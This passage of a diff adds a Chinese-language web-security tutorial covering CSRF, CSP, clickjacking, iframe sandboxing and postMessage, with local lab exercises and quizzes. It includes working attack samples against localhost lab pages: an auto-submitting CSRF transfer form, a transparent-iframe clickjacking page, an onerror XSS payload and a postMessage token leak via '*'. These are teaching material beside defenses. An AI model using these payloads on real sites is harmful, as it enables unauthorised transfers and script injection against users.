+  <li>攻击者页面里藏着一个表单，目标是银行的转账接口，页面一加载就自动提交。</li>
+  <li>浏览器发出这个跨站 POST，并且自动带上银行的 Cookie（如果 SameSite 允许）。</li>
+  <li>银行看到有效的 Cookie，执行了转账。攻击者读不到响应，但他也不需要读。</li>
+</ol>
+<div class="code"><pre><code>&lt;!-- 攻击者页面（evil/04-csrf/evil.html）--&gt;
+&lt;form id="f" method="POST" action="http://localhost:8000/bank/transfer"&gt;
+  &lt;input type="hidden" name="to" value="hacker"&gt;
+  &lt;input type="hidden" name="amount" value="5000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.getElementById('f').submit();&lt;/script&gt;  &lt;!-- 打开即提交 --&gt;</code></pre></div>
+<p>回顾第 2 章：同源策略不拦“提交”，只拦“读取”，这正好给了 CSRF 空间。如果网站用 GET 改数据，攻击更简单，一个 <code>&lt;img src="http://bank/transfer?to=hacker&amp;amount=5000"&gt;</code> 就够了。</p>
+
+<h3>4.2 怎么防：多道防线一起上</h3>
+<table class="stack">
+<thead><tr><th>防线</th><th>做法</th><th>注意</th></tr></thead>
+<tbody>
+<tr><td>SameSite Cookie</td><td>登录 Cookie 设为 <code>SameSite=Lax</code> 或 <code>Strict</code>，跨站 POST 就不带 Cookie</td><td>防不住同站的其他子域名；旧浏览器不支持；不能只靠浏览器默认值</td></tr>
+<tr><td>CSRF Token</td><td>服务器为每个会话生成随机 token，放进表单的隐藏字段，提交时核对</td><td>攻击者的页面读不到 token（同源策略）。token 要随机、和会话绑定</td></tr>
+<tr><td>检查 Origin</td><td>服务器检查请求头 <code>Origin</code> 是不是自己的源</td><td>网页里的 JS 无法伪造 Origin。也可以看 <code>Sec-Fetch-Site</code> 头</td></tr>
+<tr><td>不用 GET 改数据</td><td>修改操作只接受 POST / PUT / DELETE</td><td>这是基础，不是防御本身</td></tr>
+<tr><td>敏感操作再确认</td><td>改密码、大额转账要求重新输入密码或验证码</td><td>即使其他防线失效也能兜底</td></tr>
+</tbody></table>
+<div class="code"><pre><code>// server.js 里安全版转账的三道检查
+if (!session)                    return reject('没有登录 Cookie');   // SameSite=Lax 生效
+if (origin &amp;&amp; origin !== SITE)   return reject('Origin 不是本站');
+if (body.csrf !== session.csrf)  return reject('CSRF Token 不对');</code></pre></div>
+<p>还要记住：<b>XSS 能绕过所有 CSRF 防御</b>。攻击代码运行在你的网站里，它可以先读页面上的 token 再发请求，Origin 也是你的。所以防 XSS 永远排第一。</p>
+<aside class="lab"><h4>动手练习：偷偷转走 5000 元，再把门关上</h4><p class="files"><code>site/04-csrf/bank.html</code> · <code>site/04-csrf/bank-safe.html</code> · <code>evil/04-csrf/evil.html</code></p><ol><li>在有漏洞的银行登录（Cookie 是 <code>SameSite=None</code>），去攻击者的“领红包”页面点按钮。回来看余额和流水，Origin 列显示 <code>127.0.0.1:9000</code>。</li><li>在安全版银行登录，正常转账，在 Network 里看到隐藏的 <code>csrf</code> 字段。</li><li>回到领红包页面攻击安全版，被拒绝。看拒绝原因和终端日志，想想是哪一道防线拦下的。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary>攻击者能不能先用 fetch 读银行页面，拿到 CSRF Token 再提交？</summary><p>不能。跨源 fetch 读不到响应内容（同源策略），所以 token 是安全的。除非银行有 XSS，或者错误地配置了 CORS。</p></details><details><summary>SameSite=Lax 的 Cookie，在“从外站点链接跳到银行首页”时会带上吗？跨站提交 POST 表单时呢？</summary><p>点链接跳转是顶层 GET 导航，会带；跨站 POST 表单不会带。这就是 Lax 既不影响正常使用、又能挡住大部分 CSRF 的原因。</p></details><details><summary>接口只接收 JSON（Content-Type: application/json），是不是就不怕 CSRF？</summary><p>不完全是。跨站发 JSON 类型的 fetch 会触发预检，服务器不同意就发不出去，这确实挡住了很多情况；但如果服务器也接受表单格式，或者错误放开了 CORS，就又能攻击了。还是应该加 token 或校验 Origin。</p></details></div>
+</div></section><section class="band ch" id="ch5"><div class="wrap"><h2>第 5 章 CSP：就算被注入了，也不让它执行</h2>
+<p>CSP（内容安全策略）是服务器通过响应头告诉浏览器的一张“白名单”：这个页面只允许从哪里加载脚本、样式、图片，能不能执行内联代码。即使网站有 XSS 漏洞，注入的代码也可能因为不在白名单里而被浏览器拒绝执行。它是<b>第二道防线</b>，不能代替第 3 章的修复。</p>
+
+<h3>5.1 写法</h3>
+<div class="code"><pre><code>Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'none'
+                         └── 指令 + 允许的来源，用分号隔开 ──┘</code></pre></div>
+<table class="stack">
+<thead><tr><th>指令</th><th>管什么</th></tr></thead>
+<tbody>
+<tr><td><code>default-src</code></td><td>没有单独写的类型都用它兜底</td></tr>
+<tr><td><code>script-src</code></td><td>脚本：外部 JS、内联 &lt;script&gt;、onclick 这类内联事件、eval。防 XSS 的关键</td></tr>
+<tr><td><code>style-src</code> / <code>img-src</code> / <code>font-src</code></td><td>样式 / 图片 / 字体</td></tr>
+<tr><td><code>connect-src</code></td><td>fetch、XHR、WebSocket 能连哪里（限制数据被发出去）</td></tr>
+<tr><td><code>object-src</code></td><td>&lt;object&gt;、&lt;embed&gt; 插件，一般设 <code>'none'</code></td></tr>
+<tr><td><code>base-uri</code></td><td>限制 &lt;base&gt; 标签，防止相对路径脚本被劫持</td></tr>
+<tr><td><code>form-action</code></td><td>表单能提交到哪里</td></tr>
+<tr><td><code>frame-ancestors</code></td><td>谁能把我嵌进 iframe（第 6 章防点击劫持）</td></tr>
+</tbody></table>
+<p>常用的来源写法：<code>'self'</code>（本源）、<code>'none'</code>（全不允许）、<code>https://cdn.example.com</code>（某个域名）、<code>'nonce-随机值'</code>、<code>'sha256-哈希'</code>、<code>'strict-dynamic'</code>。危险的写法：<code>'unsafe-inline'</code>（允许所有内联脚本，CSP 对 XSS 基本失效）和 <code>'unsafe-eval'</code>（允许 eval）。</p>
+
+<h3>5.2 nonce：只放行“自己人”的内联脚本</h3>
+<p>很多页面离不开内联脚本。nonce 的做法是：服务器每次响应都生成一个随机数，写进 CSP 头，同时写进自己合法的 script 标签上。攻击者注入的脚本不知道这次的随机数，就无法执行。</p>
+<div class="code"><pre><code>Content-Security-Policy: script-src 'nonce-R4nd0m8yt3s'; object-src 'none'; base-uri 'none'
+
+&lt;script nonce="R4nd0m8yt3s"&gt; /* 自己的脚本：执行 */ &lt;/script&gt;
+&lt;script&gt; /* 注入的脚本：没有 nonce，被拦截 */ &lt;/script&gt;
+&lt;img src=x onerror="..."&gt; &lt;!-- 内联事件：被拦截 --&gt;</code></pre></div>
+<p>nonce 必须<b>每次响应都重新随机生成</b>，写死一个固定值就等于没有。现在推荐的“严格 CSP”写法是 <code>script-src 'nonce-...' 'strict-dynamic'; object-src 'none'; base-uri 'none'</code>：只信任带 nonce 的脚本以及它们动态加载的脚本，而不是维护一长串域名白名单。</p>
+
+<h3>5.3 常见错误</h3>
+<ul>
+  <li><code>script-src</code> 里有 <code>'unsafe-inline'</code>：注入的 onerror 照样执行。</li>
+  <li>把整个公共 CDN 加进白名单：攻击者可以从同一个 CDN 加载一个旧版本的库，借它的功能执行任意代码。</li>
+  <li>只写了 <code>script-src</code>，忘了 <code>object-src 'none'</code> 和 <code>base-uri 'none'</code>。</li>
+  <li>用 <code>&lt;meta&gt;</code> 标签写 CSP：<code>frame-ancestors</code> 在 meta 里不生效。</li>
+  <li>一上来就强制执行把网站搞坏了。可以先用 <code>Content-Security-Policy-Report-Only</code> 头，只报告不拦截，观察一段时间再切换。</li>
+</ul>
+<aside class="lab"><h4>动手练习：给有漏洞的留言板穿上护甲</h4><p class="files"><code>site/05-csp/board-csp.html</code> · <code>site/05-csp/nonce.html</code> · <code>site/05-csp/playground.html</code></p><ol><li>board-csp.html 的渲染代码仍然用 innerHTML，但响应头有 CSP。发一条 <code>&lt;img src=x onerror="alert('XSS')"&gt;</code>，没有弹窗，Console 里有 CSP 报错。</li><li>nonce.html：刷新几次，查看源代码，nonce 每次都变。三个脚本只有带 nonce 的那个执行了。</li><li>playground.html：依次点预设策略，看 7 项测试哪些被拦截。重点对比 <code>script-src 'self'</code> 和加了 <code>'unsafe-inline'</code> 之后的差别。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary>CSP 拦住了 onerror 里的脚本，那恶意的 &lt;img&gt; 标签还在页面里吗？</summary><p>还在。CSP 只阻止脚本执行，注入本身仍然发生了，比如攻击者仍能插入假的链接或文字。所以漏洞本身还要修。</p></details><details><summary>为什么 <code>default-src 'self'</code> 会让练习 5-3 的“跨站图片”和“fetch 到其他站”也被拦？</summary><p>因为 img-src 和 connect-src 没有单独写，会回落到 default-src，而它只允许本源。</p></details></div>
+</div></section><section class="band ch" id="ch6"><div class="wrap"><h2>第 6 章 iframe：防止被别人嵌套，也安全地嵌别人</h2>
+<p><code>&lt;iframe&gt;</code> 能把一个网页嵌进另一个网页。第 2 章说过，嵌入是跨源允许的，只是父页面和 iframe 之间不能互相读 DOM。这带来两个方向的问题：<b>别人嵌入你</b>（点击劫持），以及<b>你嵌入别人</b>（不可信内容）。</p>
+
+<h3>6.1 点击劫持</h3>
+<p>攻击者把你的网站放进一个<b>透明的</b> iframe，盖在一个诱人的按钮上面。用户以为点的是“领奖”，实际点的是 iframe 里你网站上的“删除账号”。因为 iframe 里是真正的网站，用户的登录状态也是真的。</p>
+<div class="code"><pre><code>&lt;!-- 攻击者页面 evil/06-iframe/clickjack.html 的核心 --&gt;
+&lt;button id="bait"&gt;点我领奖&lt;/button&gt;               &lt;!-- 看得见的诱饵 --&gt;
+&lt;iframe src="http://localhost:8000/06-iframe/settings.html"
+        style="position:absolute; top:0; left:0; opacity:0.0001; z-index:2"&gt;&lt;/iframe&gt;
+&lt;!-- iframe 几乎完全透明，盖在诱饵上面，接住了所有点击 --&gt;</code></pre></div>
+<p><b>防御：告诉浏览器“不准别人嵌我”</b>。这必须由<b>被嵌入的网站</b>通过响应头设置：</p>
+<div class="code"><pre><code>Content-Security-Policy: frame-ancestors 'none'      ← 谁都不准嵌（推荐）
+Content-Security-Policy: frame-ancestors 'self'      ← 只允许自己的页面嵌
+X-Frame-Options: DENY                                 ← 老写法，兼容旧浏览器
+X-Frame-Options: SAMEORIGIN</code></pre></div>
+<p>两个都设置时，现代浏览器以 <code>frame-ancestors</code> 为准。<code>X-Frame-Options: ALLOW-FROM</code> 已经被淘汰，需要允许特定网站嵌入时用 <code>frame-ancestors https://partner.example.com</code>。另外，SameSite=Lax 的登录 Cookie 在跨站 iframe 里不会发送，iframe 里的页面会处于未登录状态，这也间接削弱了点击劫持。</p>
+
+<h3>6.2 sandbox：安全地嵌入不可信内容</h3>
+<p>要嵌入广告、用户上传的 HTML、第三方小组件时，可以给 iframe 加 <code>sandbox</code> 属性。<b>只写 sandbox、不加任何值时限制最严</b>，然后用 <code>allow-*</code> 逐项放开：</p>
+<table class="stack">
+<thead><tr><th>值</th><th>放开什么</th></tr></thead>
+<tbody>
+<tr><td>（空）</td><td>什么都不允许：不能跑脚本、不能提交表单、不能弹窗，并且被当成一个独立的 <code>null</code> 源</td></tr>
+<tr><td><code>allow-scripts</code></td><td>允许运行 JS（仍然是 null 源，读不了 Cookie 和父页面）</td></tr>
+<tr><td><code>allow-same-origin</code></td><td>保留它真实的源</td></tr>
+<tr><td><code>allow-forms</code></td><td>允许提交表单</td></tr>
+<tr><td><code>allow-popups</code></td><td>允许 window.open、target=_blank</td></tr>
+<tr><td><code>allow-modals</code></td><td>允许 alert、confirm、prompt</td></tr>
+<tr><td><code>allow-top-navigation</code></td><td>允许把整个页面跳转走（危险，可以把用户带到钓鱼页）。<code>allow-top-navigation-by-user-activation</code> 只在用户点击时允许</td></tr>
+</tbody></table>
+<p class="warn"><b>危险组合</b>：<code>allow-scripts</code> + <code>allow-same-origin</code>，并且嵌入的是<b>同源</b>页面。这时 iframe 里的脚本和父页面同源，可以直接访问父页面，甚至删掉自己的 sandbox 属性，沙箱形同虚设。所以不可信内容应该放在<b>单独的域名</b>上（很多网站用专门的 usercontent 域名），或者不给 allow-same-origin。</p>
+<aside class="lab"><h4>动手练习：劫持一次点击，再玩坏一个沙箱</h4><p class="files"><code>evil/06-iframe/clickjack.html</code> · <code>site/06-iframe/settings(-safe).html</code> · <code>site/06-iframe/sandbox.html</code></p><ol><li>在 clickjack.html 点“点我领奖”，然后把透明度拉到 0.5，看清你实际点了什么。</li><li>把目标切到防护版，iframe 无法显示，Console 里有 frame-ancestors 的报错。</li><li>sandbox.html：从“全不勾”开始，逐个打开 allow-* 选项，点 iframe 里的按钮看效果。</li><li>选“同源”并勾选 allow-scripts + allow-same-origin，点“逃逸”。再换成“跨源”重试，对比结果。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary>防点击劫持的响应头应该加在攻击者页面上，还是被嵌入的页面上？</summary><p>被嵌入的页面（你自己的网站）。是被嵌入方告诉浏览器“不准把我放进别人的 iframe”。</p></details><details><summary>sandbox="allow-scripts" 的 iframe 里，为什么 document.cookie 会报错？</summary><p>因为没有 allow-same-origin 时，iframe 被当成一个独特的 null 源，它没有任何 Cookie 和存储可以访问。</p></details></div>
+</div></section><section class="band ch" id="ch7"><div class="wrap"><h2>第 7 章 postMessage：跨窗口传消息时，先问清是谁</h2>
+<p>同源策略禁止不同源的窗口互相读写，但有时确实需要通信：主页面和嵌入的支付组件、登录弹窗和打开它的页面。<code>postMessage</code> 就是浏览器提供的<b>合法跨源通道</b>。通道本身是安全的，漏洞几乎都出在使用方式上。</p>
+
+<h3>7.1 基本用法</h3>
+<div class="code"><pre><code>// 发送方：给某个窗口发消息，第二个参数是“只发给这个源”
+iframe.contentWindow.postMessage({ type: 'notice', text: '你好' }, 'http://localhost:8000');
+window.opener.postMessage({ type: 'token', token }, 'http://localhost:8000');
+
+// 接收方：监听 message 事件
+window.addEventListener('message', (event) =&gt; {
+  event.origin   // 发送方的源，由浏览器填写，无法伪造
+  event.data     // 消息内容，可以是对象
+  event.source   // 发送方的窗口，可以用它回信
+});</code></pre></div>
+
+<h3>7.2 三个常见错误</h3>
+<p><b>错误一：接收方不检查 <code>event.origin</code>。</b>任何网站都可以嵌入或打开你的页面，然后给它发消息。</p>
+<p><b>错误二：接收方把消息内容当成可信的。</b>拿去 innerHTML、eval、跳转，就会变成 XSS（练习 7-2 正是这样）。</p>
+<p><b>错误三：发送方的 targetOrigin 写成 <code>'*'</code>。</b>敏感数据会发给“当前在那个窗口里的任何人”。如果打开登录弹窗的是攻击者页面，token 就发给了攻击者（练习 7-4）。</p>
+<div class="code"><pre><code>// 有漏洞
+window.addEventListener('message', (e) =&gt; {
+  box.innerHTML = e.data.text;                 // 不看来源，直接当 HTML
+});
+window.opener.postMessage({ token }, '*');     // 谁打开我就发给谁
+
+// 修复
+const TRUSTED = ['http://localhost:8000'];
+window.addEventListener('message', (e) =&gt; {
+  if (!TRUSTED.includes(e.origin)) return;     // 1. 精确比较来源
+  if (typeof e.data?.text !== 'string') return; // 2. 检查数据格式
+  box.textContent = e.data.text;               // 3. 当纯文本用
+});
+window.opener.postMessage({ token }, 'http://localhost:8000');  // 指定目标源</code></pre></div>
+<p>检查来源一定要<b>完整、精确地比较</b>。下面这些写法都能被绕过：</p>
+<ul>
+  <li><code>e.origin.indexOf('example.com') !== -1</code>：攻击者注册 <code>example.com.evil.net</code> 就能通过。</li>
+  <li><code>e.origin.endsWith('example.com')</code>：攻击者注册 <code>notexample.com</code> 就能通过。</li>
+  <li>正则 <code>/https:\/\/.*example.com/</code>：没有用 ^ 和 $ 锚定，点号也没转义。</li>
+</ul>
+<aside class="lab"><h4>动手练习：伪造一条消息，截获一个 token</h4><p class="files"><code>site/07-postmessage/home.html</code> · <code>evil/07-postmessage/evil.html</code> · <code>site/07-postmessage/app.html</code> · <code>evil/07-postmessage/steal.html</code></p><ol><li>home.html：看正常的父页面怎样给通知组件发消息。</li><li>evil.html：攻击者嵌入同一个组件，发一条带 onerror 的消息。弹窗里显示的域名是 <code>localhost</code>，代码跑在了正规网站里。再攻击修复版，消息被丢弃。</li><li>app.html：正常打开登录弹窗，token 传回主页面。</li><li>steal.html：攻击者自己打开有漏洞的弹窗，收到了 token；换成修复版，什么也收不到。</li></ol></aside>
+<div class="quiz"><h4>自测</h4><details><summary>攻击者能不能伪造 event.origin？</summary><p>不能。它由浏览器根据发送方页面的真实源填写，页面里的 JS 改不了。所以它是可靠的检查依据，前提是比较方式正确。</p></details><details><summary>发送的内容不敏感（比如“调整 iframe 高度”），用 '*' 可以吗？</summary><p>发送方可以，因为内容不敏感，被谁收到都无所谓。但接收方仍然要检查来源和格式，否则攻击者可以发假的高度值或者其他指令。</p></details></div>
+</div></section><section class="band ch" id="ch8"><div class="wrap"><h2>第 8 章 总结：一张速查表</h2>
+<p>六类问题都可以归结到第 2 章那句话：<b>同源策略拦读取，不拦发送和嵌入</b>。XSS 让攻击者直接进到源里面；CSRF 利用“能发送”；点击劫持利用“能嵌入”；postMessage 是开给跨源通信的门，要自己守好。</p>
+<table class="stack cheat">
+<thead><tr><th>问题</th><th>一句话原理</th><th>主要防御</th><th>相关头 / API</th></tr></thead>
+<tbody>
+<tr><td>XSS</td><td>用户数据被当成代码，在你的源里执行</td><td>textContent、输出转义、DOMPurify、检查 URL 协议</td><td>HttpOnly、CSP</td></tr>
+<tr><td>CSRF</td><td>浏览器自动带 Cookie，别的网站替你发请求</td><td>SameSite、CSRF Token、校验 Origin</td><td>SameSite、Origin、Sec-Fetch-Site</td></tr>
+<tr><td>CSP</td><td>白名单，不在名单里的脚本不执行</td><td>nonce + strict-dynamic，禁 unsafe-inline</td><td>Content-Security-Policy(-Report-Only)</td></tr>
+<tr><td>点击劫持</td><td>透明 iframe 骗用户点击</td><td>禁止被嵌入</td><td>frame-ancestors、X-Frame-Options</td></tr>
+<tr><td>不可信 iframe</td><td>嵌入的内容做了不该做的事</td><td>sandbox 最小授权，不可信内容放独立域名</td><td>sandbox、allow-*</td></tr>
+<tr><td>postMessage</td><td>不验证消息来源，或把数据发给任意窗口</td><td>精确校验 origin、校验格式、指定 targetOrigin</td><td>event.origin、targetOrigin</td></tr>
+<tr><td>CORS 配置错误</td><td>服务器把读取权限开给了不该开的源</td><td>只允许明确列出的源，带凭证时更要谨慎</td><td>Access-Control-Allow-*</td></tr>
+</tbody></table>
+
+<h3>下一步学什么</h3>
+<ul>
+  <li><a href="https://portswigger.net/web-security">PortSwigger Web Security Academy</a>：免费，每个主题都有在线靶场，从易到难，最适合接着练。</li>
+  <li><a href="https://cheatsheetseries.owasp.org/">OWASP Cheat Sheet Series</a>：XSS Prevention、CSRF Prevention、Clickjacking Defense 几篇是防御的标准参考。</li>
+  <li><a href="https://developer.mozilla.org/zh-CN/docs/Web/Security">MDN Web 安全</a>：同源策略、CSP、Cookie 等概念的权威文档，有中文版。</li>
+  <li><a href="https://web.dev/articles/strict-csp">web.dev：Strict CSP</a>：怎样在真实项目里部署基于 nonce 的 CSP。</li>
+  <li>继续扩展本地练习：试着给 server.js 加一个 Sec-Fetch-Site 检查，或者给留言板接入 DOMPurify 支持加粗和链接。</li>
+</ul>
+</div></section>
+</main>
+<footer class="band"><div class="wrap">
+  <p>练习文件：<code>frontend-security-labs.zip</code>，解压后运行 <code>node server.js</code>。所有攻击示例只用于你自己电脑上的学习环境。</p>
+</div></footer>
+<script>
+{
+  // 代码块的复制按钮
+  for (const box of document.querySelectorAll('.code')) {
+    const b = document.createElement('button');
+    b.className = 'copy'; b.type = 'button'; b.textContent = '复制';
+    b.addEventListener('click', async () => {
+      try { await navigator.clipboard.writeText(box.querySelector('code').textContent); b.textContent = '已复制'; }
+      catch (e) { b.textContent = '请手动选择'; }
+      setTimeout(() => { b.textContent = '复制'; }, 1600);
+    });
+    box.appendChild(b);
+  }
+
+  // 当前章节高亮
+  const links = [...document.querySelectorAll('#toc a')];
+  const io = new IntersectionObserver((es) => {
+    for (const e of es) if (e.isIntersecting) {
+      links.forEach(a => a.classList.toggle('on', a.getAttribute('href') === '#' + e.target.id));
+    }
+  }, { rootMargin: '-40% 0px -55% 0px' });
+  document.querySelectorAll('section.ch').forEach(s => io.observe(s));
+
+  // 地图
+  const s = document.getElementById('map');
+  const routes = [
+    { name: 'XSS', ch: '第 3 章', def: 'CSP 与转义' },
+    { name: 'CSRF', ch: '第 4 章', def: 'SameSite 与 Token' },
+    { name: '点击劫持', ch: '第 6 章', def: 'frame-ancestors' },
+    { name: 'postMessage', ch: '第 7 章', def: '校验 origin' },
+  ];
+  const ell = (cx, cy, rx, ry, f, extra) => `<ellipse cx="${cx}" cy="${cy}" rx="${rx}" ry="${ry}" fill="${f}" ${extra || ''}/>`;
+  function island(cx, cy, rx, ry, fill, edge) {
+    let out = '';
+    for (const k of [1.5, 1.34, 1.18]) out += ell(cx, cy, rx * k, ry * k, 'none', `stroke="var(--brown)" stroke-opacity="${0.5 - (k - 1)}" stroke-width="1.2"`);
+    out += ell(cx + 6, cy + 8, rx, ry, 'rgba(19,36,46,.18)');
+    out += ell(cx, cy, rx, ry, fill, `stroke="${edge}" stroke-width="3"`);
+    out += ell(cx - rx * 0.12, cy - ry * 0.16, rx * 0.72, ry * 0.6, 'rgba(255,255,255,.22)');
+    return out;
+  }
+  function draw() {
+    const W = s.clientWidth;
+    const narrow = W < 640;
+    const H = s.clientHeight;
+    const reduce = matchMedia('(prefers-reduced-motion: reduce)').matches;
+    let g = '<defs><pattern id="waves" width="28" height="14" patternUnits="userSpaceOnUse"><path d="M0 10 q7 -6 14 0 t14 0" fill="none" stroke="var(--ink)" stroke-opacity=".08"/></pattern></defs>';
+    g += `<rect width="${W}" height="${H}" fill="url(#waves)"/>`;
+    if (!narrow) {
+      const L = { cx: W * 0.2, cy: H * 0.55, rx: W * 0.17, ry: H * 0.34 };
+      const R = { cx: W * 0.85, cy: H * 0.55, rx: W * 0.12, ry: H * 0.27 };
+      const bx = W * 0.56;
+      g += island(L.cx, L.cy, L.rx, L.ry, '#1d4ed8', '#163fae') + island(R.cx, R.cy, R.rx, R.ry, '#b91c1c', '#8f1515');
+      g += `<line x1="${bx}" y1="48" x2="${bx}" y2="${H - 12}" stroke="var(--ink)" stroke-width="2" stroke-dasharray="2 7" stroke-linecap="round"/>`;
+      g += `<text x="${bx}" y="32" text-anchor="middle">同源策略边界：能发送、能嵌入，不能读取</text>`;
+      g += `<text x="${L.cx}" y="${L.cy - L.ry * 0.72}" text-anchor="middle" style="fill:#fff;stroke:#163fae">正规网站 localhost:8000</text>`;
+      g += `<text x="${R.cx}" y="${R.cy - R.ry * 0.55}" text-anchor="middle" style="fill:#fff;stroke:#8f1515">攻击者 127.0.0.1:9000</text>`;
+      routes.forEach((r, i) => {
+        const y = H * (0.42 + 0.14 * i);
+        const x1 = R.cx - R.rx * 0.55, x2 = L.cx + L.rx * 0.62;
+        const d = `M${x1} ${y} C ${W * 0.66} ${y - 34}, ${W * 0.46} ${y - 34}, ${x2} ${y}`;
+        g += `<path id="r${i}" d="${d}" fill="none" stroke="var(--mag)" stroke-width="3" stroke-dasharray="9 7"/>`;
+        g += `<rect x="${x2 - 9}" y="${y - 9}" width="18" height="18" rx="3" fill="var(--brown)" stroke="#fff" stroke-width="2"/>`;
+        g += `<text x="${x2 - 16}" y="${y + 5}" text-anchor="end" style="fill:#fff;stroke:#163fae">${r.def}</text>`;
+        g += `<text x="${W * 0.47}" y="${y - 30}" text-anchor="middle">${r.name} <tspan style="font-weight:400">${r.ch}</tspan></text>`;
+        if (!reduce) g += `<circle class="ship" r="6" fill="var(--mag)" stroke="#fff" stroke-width="2"><animateMotion dur="${5 + i}s" repeatCount="indefinite" begin="${i * 0.8}s"><mpath href="#r${i}"/></animateMotion></circle>`;
+      });
+    } else {
+      const L = { cx: W / 2, cy: H * 0.2, rx: W * 0.42, ry: H * 0.14 };
+      const R = { cx: W / 2, cy: H * 0.86, rx: W * 0.34, ry: H * 0.09 };
+      const by = H * 0.5;
+      g += island(L.cx, L.cy, L.rx, L.ry, '#1d4ed8', '#163fae') + island(R.cx, R.cy, R.rx, R.ry, '#b91c1c', '#8f1515');
+      g += `<line x1="10" y1="${by}" x2="${W - 10}" y2="${by}" stroke="var(--ink)" stroke-width="2" stroke-dasharray="2 7" stroke-linecap="round"/>`;
+      g += `<text x="${L.cx}" y="${L.cy + 5}" text-anchor="middle" style="fill:#fff;stroke:#163fae">正规网站 localhost:8000</text>`;
+      g += `<text x="${R.cx}" y="${R.cy + 5}" text-anchor="middle" style="fill:#fff;stroke:#8f1515">攻击者 127.0.0.1:9000</text>`;
+      routes.forEach((r, i) => {
+        const x = W * (0.14 + 0.24 * i);
+        const y1 = R.cy - R.ry * 0.9 - 6, y2 = L.cy + L.ry + 14;
+        g += `<path id="r${i}" d="M${x} ${y1} C ${x + 18} ${H * 0.6}, ${x - 18} ${H * 0.42}, ${x} ${y2}" fill="none" stroke="var(--mag)" stroke-width="3" stroke-dasharray="9 7"/>`;
+        g += `<rect x="${x - 8}" y="${y2 - 8}" width="16" height="16" rx="3" fill="var(--brown)" stroke="#fff" stroke-width="2"/>`;
+        g += `<text x="${x}" y="${H * 0.62 + (i % 2) * 34}" text-anchor="middle">${r.name}</text>`;
+        if (!reduce) g += `<circle class="ship" r="5" fill="var(--mag)" stroke="#fff" stroke-width="2"><animateMotion dur="${5 + i}s" repeatCount="indefinite" begin="${i * 0.8}s"><mpath href="#r${i}"/></animateMotion></circle>`;
+      });
+      g += `<text x="12" y="${by - 10}">同源策略边界</text>`;
+    }
+    s.innerHTML = g;
+  }
+  const ro = new ResizeObserver(draw);
+  ro.observe(s);
+}
+</script>
+</body>
+</html>
